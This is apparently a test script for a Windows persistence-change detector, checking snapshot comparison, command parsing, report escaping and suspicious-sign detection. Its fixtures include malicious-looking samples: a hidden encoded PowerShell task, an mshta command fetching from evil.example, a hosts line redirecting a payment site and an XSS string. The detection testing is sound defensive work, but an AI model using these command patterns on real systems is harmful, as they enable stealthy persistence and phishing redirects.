@@ -1,0 +1,174 @@
+# Runs all tests. No extra modules are needed: powershell -File tests\run.ps1
+# -Live also changes this PC for a moment (startup entry, task, hosts line). Use it only on a throwaway machine.
+param([switch]$Live)
+Set-StrictMode -Version 2
+$ErrorActionPreference = 'Stop'
+$tool = Join-Path $PSScriptRoot '..\residue.ps1'
+. $tool
+
+$script:Failures = 0
+function Test([string]$title, [scriptblock]$body) {
+    try { & $body; Write-Host "ok    $title" -ForegroundColor Green }
+    catch { $script:Failures++; Write-Host "FAIL  $title`n      $($_.Exception.Message) (line $($_.InvocationInfo.ScriptLineNumber))" -ForegroundColor Red }
+}
+function Same($actual, $expected) { if ([string]$actual -cne [string]$expected) { throw "expected [$expected] but got [$actual]" } }
+function True($value, [string]$message = 'expected something true') { if (-not $value) { throw $message } }
+
+function Snap($items, $unread = @{}, $admin = $false) {
+    # Goes through JSON, as real snapshots do.
+    [pscustomobject]@{ format = 'residue-snapshot-1'; taken = 'now'; admin = $admin; unread = [pscustomobject]$unread; skipped = [pscustomobject]@{}; items = @($items) } |
+        ConvertTo-Json -Depth 6 | ConvertFrom-Json
+}
+$temp = Join-Path ([IO.Path]::GetTempPath()) "residue-test-$PID"
+[void](New-Item -ItemType Directory -Path $temp)
+$notepad = "$env:SystemRoot\System32\notepad.exe"
+
+try {
+    Test 'compare: finds added, removed and changed items' {
+        $a = Snap @((New-Entry startup 'a' 'a' @{ command = 'x' }), (New-Entry startup 'b' 'b' @{ command = 'x' }), (New-Entry startup 'same' 'same' @{ command = 'x' }))
+        $b = Snap @((New-Entry startup 'b' 'b' @{ command = 'X'; where = 'k' }), (New-Entry startup 'c' 'c' @{ command = 'x' }), (New-Entry startup 'same' 'same' @{ command = 'x' }))
+        $changes = @(Compare-Snapshot $a $b)
+        Same (($changes | ForEach-Object { "$($_.item.id)=$($_.change)" }) -join ' ') 'a=removed b=changed c=added'
+        Same (($changes[1].fields | ForEach-Object field) -join ' ') 'command where'
+    }
+    Test 'compare: an unreadable area is reported, never shown as removed' {
+        $a = Snap @((New-Entry defender 'Path\C:\x' 'C:\x' @{ kind = 'path' }))
+        $r = New-Result $a (Snap @() @{ defender = 'needs administrator rights' })
+        Same $r.findings.Count 0
+        True ($r.warnings -match 'Not compared: Antivirus exception')
+    }
+    Test 'compare: unreadable services also hide drivers' {
+        Same @(Compare-Snapshot (Snap @((New-Entry driver 'd' 'd' @{ start = 'boot' }))) (Snap @() @{ service = 'no' })).Count 0
+    }
+    Test 'compare: different administrator rights give a warning' {
+        True ((New-Result (Snap @()) (Snap @() @{} $true)).warnings -match 'administrator')
+    }
+    Test 'program path: understands the ways Windows writes commands' {
+        $cases = [ordered]@{
+            '"C:\Program Files\A B\c.exe" /x'     = 'C:\Program Files\A B\c.exe'
+            'C:\Program Files\A B\c.exe -k net'   = 'C:\Program Files\A B\c.exe'
+            '\SystemRoot\System32\drivers\d.sys'  = "$env:SystemRoot\System32\drivers\d.sys"
+            'system32\drivers\d.sys'              = "$env:SystemRoot\system32\drivers\d.sys"
+            '\??\C:\x\d.sys'                      = 'C:\x\d.sys'
+            '%SystemRoot%\system32\notepad.exe a' = "$env:SystemRoot\system32\notepad.exe"
+            ''                                    = ''
+        }
+        foreach ($c in $cases.Keys) { True ((Get-ProgramPath $c) -ieq $cases[$c]) "$c became $(Get-ProgramPath $c)" }
+        True ((Get-ProgramPath 'cmd /c dir') -like '*\System32\cmd.exe')
+    }
+    Test 'clues: a normal signed Windows program raises none' {
+        Same @(Get-Clues (New-Entry startup 'n' 'n' @{ command = "`"$notepad`"" })).Count 0
+        Same (Add-Explanation ([pscustomobject]@{ change = 'added'; fields = @(); item = New-Entry startup 'n' 'n' @{ command = $notepad } })).level 'notice'
+    }
+    Test 'clues: each suspicious sign is recognised' {
+        $cases = @(
+            @('startup', 'x', @{ command = 'C:\Users\a\AppData\Local\Temp\x.exe' }, 'temporary'),
+            @('task', 'x', @{ command = 'powershell -w hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBi' }, 'encoded'),
+            @('task', 'x', @{ command = 'mshta.exe https://evil.example/a' }, 'web address'),
+            @('startup', 'x', @{ command = 'C:\ProgramData\svchost.exe' }, 'name of a Windows program'),
+            @('service', 'x', @{ command = "$env:SystemRoot\System32\svchost.exe -k a"; library = 'C:\Users\Public\a.dll' }, 'temporary'),
+            @('task', 'x', @{ command = $notepad; hidden = $true }, 'hidden'),
+            @('extension', 'x', @{ forced = $true }, 'policy'),
+            @('hosts', 'www.paypal.com', @{ address = '1.2.3.4' }, 'payment')
+        )
+        foreach ($c in $cases) { True ((Get-Clues (New-Entry $c[0] 'id' $c[1] $c[2])) -match $c[3]) "missed: $($c[3])" }
+    }
+    Test 'clues: harmless look-alikes raise none' {
+        foreach ($i in (New-Entry startup 'e' 'e' @{ command = "$env:SystemRoot\explorer.exe" }), (New-Entry service 's' 's' @{ command = "$env:SystemRoot\System32\svchost.exe -k netsvcs" }),
+            (New-Entry hosts 'h' 'reset.example' @{ address = '127.0.0.1' }), (New-Entry task 't' 't' @{ command = 'component {123}' })) {
+            Same (@(Get-Clues $i) -join '|') ''
+        }
+    }
+    Test 'clues: an unsigned program is pointed out' {
+        $file = Join-Path $PSScriptRoot 'unsigned-sample.ps1'
+        Set-Content -LiteralPath $file -Value '1'
+        try { True ((Get-Clues (New-Entry startup 'u' 'u' @{ command = "`"$file`"" })) -match 'not signed') } finally { Remove-Item -LiteralPath $file }
+    }
+    Test 'publisher: shown for a signed program, but not for a tool that runs something else' {
+        $explain = { param($command) (Add-Explanation ([pscustomobject]@{ change = 'added'; fields = @(); item = New-Entry startup 'n' 'n' @{ command = $command } })).publisher }
+        True ((& $explain $notepad) -match 'Microsoft')
+        Same (& $explain 'powershell.exe -File C:\x.ps1') ''
+    }
+    Test 'readers: scheduled task' {
+        $t = ConvertFrom-TaskXml '\A\B' '<?xml version="1.0" encoding="UTF-16"?><Task xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"><Triggers><LogonTrigger/><TimeTrigger/></Triggers><Principals><Principal><UserId>S-1-5-18</UserId><RunLevel>HighestAvailable</RunLevel></Principal></Principals><Settings><Hidden>true</Hidden></Settings><Actions><Exec><Command>C:\a b\c.exe</Command><Arguments>/q</Arguments></Exec></Actions></Task>'
+        Same $t.name 'A\B'; Same $t.detail.command '"C:\a b\c.exe" /q'; Same $t.detail.triggers 'Logon, Time'
+        Same "$($t.detail.account) $($t.detail.highest) $($t.detail.hidden) $($t.detail.enabled)" 'S-1-5-18 True True True'
+    }
+    Test 'readers: firewall rules, only active inbound ones that allow' {
+        $rule = 'v2.30|Action=Allow|Active=TRUE|Dir=In|Protocol=6|LPort=80|LPort=443|App=C:\a.exe|Name=Web|'
+        $r = ConvertFrom-FirewallRule 'id' $rule
+        Same "$($r.name) $($r.detail.ports) $($r.detail.from) $($r.detail.command)" 'Web 80 anywhere C:\a.exe'
+        foreach ($other in $rule.Replace('Allow', 'Block'), $rule.Replace('TRUE', 'FALSE'), $rule.Replace('=In', '=Out')) { True (-not (ConvertFrom-FirewallRule 'id' $other)) }
+    }
+    Test 'readers: hosts file' {
+        $file = Join-Path $temp 'hosts'
+        [IO.File]::WriteAllText($file, "# comment`r`n127.0.0.1 localhost`r`n  1.2.3.4`tBank.example www.bank.example # note`r`n`r`n")
+        Same ((Read-Hosts $file | ForEach-Object id) -join ', ') 'localhost 127.0.0.1, bank.example 1.2.3.4, www.bank.example 1.2.3.4'
+        Same @(Read-Hosts (Join-Path $temp 'missing')).Count 0
+    }
+    Test 'readers: browser extensions, including a broken one' {
+        $root = Join-Path $temp 'Google\Chrome\User Data\Default\Extensions'
+        foreach ($n in 'good', 'broken') { [void](New-Item -ItemType Directory -Path "$root\$n\1.0") }
+        Set-Content "$root\good\1.0\manifest.json" '{"name":"Notes","permissions":["tabs",{"usb":1}],"host_permissions":["<all_urls>"]}'
+        Set-Content "$root\broken\1.0\manifest.json" '{'
+        $found = @(Read-Extension $temp $temp | Where-Object { $_.id -like 'Chrome\*' } | Sort-Object name)
+        Same (($found | ForEach-Object name) -join ' ') 'broken Notes'
+        Same $found[1].detail.permissions 'tabs, <all_urls>'
+    }
+    Test 'readers: startup folder shortcut' {
+        $link = (New-Object -ComObject WScript.Shell).CreateShortcut("$temp\s.lnk"); $link.TargetPath = $notepad; $link.Arguments = '/a'; $link.Save()
+        True ((Read-Startup @() @($temp) | Where-Object name -eq 's').detail.command -ieq "`"$notepad`" /a")
+    }
+    Test 'report: text from other programs cannot become HTML or terminal codes' {
+        $bad = '<img src=x onerror=alert(1)>"' + [char]27 + '[31m'
+        $r = New-Result (Snap @()) (Snap @((New-Entry startup $bad $bad @{ command = $bad })))
+        $html = ConvertTo-Report $r
+        True ($html -notmatch '<img') 'unescaped HTML'
+        True (-not $html.Contains([string][char]27)) 'control character in report'
+        True ($html -match '&lt;img')
+    }
+    Test 'report: every area has an explanation and a valid level' {
+        foreach ($k in @($Readers.Keys) + 'driver') {
+            foreach ($p in 'label', 'what', 'why', 'undo') { True $Areas[$k][$p] "$k has no $p" }
+            True ($LevelNames.Contains($Areas[$k].level))
+        }
+    }
+    Test 'command line: errors are clear and existing snapshots are kept' {
+        $out = & $tool after -Folder $temp -Name nothing 6>&1 | Out-String
+        True ($out -match 'Run .\\residue before first') $out
+        Set-Content "$temp\kept-before.json" 'precious'
+        $out = & $tool before -Folder $temp -Name kept 6>&1 | Out-String
+        True ($out -match 'already exists') $out
+        Same (Get-Content "$temp\kept-before.json") 'precious'
+        $out = & $tool compare "$temp\kept-before.json" "$temp\kept-before.json" -Folder $temp 6>&1 | Out-String
+        True ($out -match 'not a Residue snapshot') $out
+    }
+    Test 'this PC: a real snapshot reads the main areas and compares cleanly with itself' {
+        $s = New-Snapshot
+        foreach ($area in 'task', 'service', 'driver', 'cert', 'firewall', 'path', 'program', 'hijack') { True (@($s.items | Where-Object area -eq $area).Count) "nothing read for $area" }
+        $copy = ConvertTo-Json $s -Depth 6 | ConvertFrom-Json
+        Same @(Compare-Snapshot $copy $copy).Count 0
+        Same @($s.items | Group-Object { "$($_.area)|$($_.id)" } | Where-Object { $_.Count -gt 1 -and $_.Name -notlike 'path|*' }).Count 0
+    }
+    if ($Live) {
+        Test 'live: real changes are found' {
+            $run = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; $hosts = "$env:SystemRoot\System32\drivers\etc\hosts"; $saved = [IO.File]::ReadAllBytes($hosts)
+            & $tool before -Folder $temp -Name live 6>$null
+            try {
+                Set-ItemProperty $run 'ResidueTest' 'cmd /c echo https://example.com'
+                [void](schtasks /create /f /tn ResidueTest /sc onlogon /tr notepad.exe)
+                Add-Content $hosts "`r`n127.0.0.1 residue.example"
+                $r = & $tool after -Folder $temp -Name live -Json | Out-String | ConvertFrom-Json
+            } finally {
+                Remove-ItemProperty $run 'ResidueTest' -ErrorAction SilentlyContinue
+                [void](schtasks /delete /f /tn ResidueTest)
+                [IO.File]::WriteAllBytes($hosts, $saved)
+            }
+            $found = @($r.findings | Where-Object change -eq 'added' | ForEach-Object { "$($_.area):$($_.name)" })
+            foreach ($wanted in 'startup:ResidueTest', 'task:ResidueTest', 'hosts:residue.example') { True ($found -contains $wanted) "missing $wanted in $($found -join ', ')" }
+        }
+    }
+} finally { Remove-Item -LiteralPath $temp -Recurse -Force }
+
+if ($script:Failures) { Write-Host "$script:Failures failed" -ForegroundColor Red; exit 1 }
+Write-Host 'All tests passed' -ForegroundColor Green
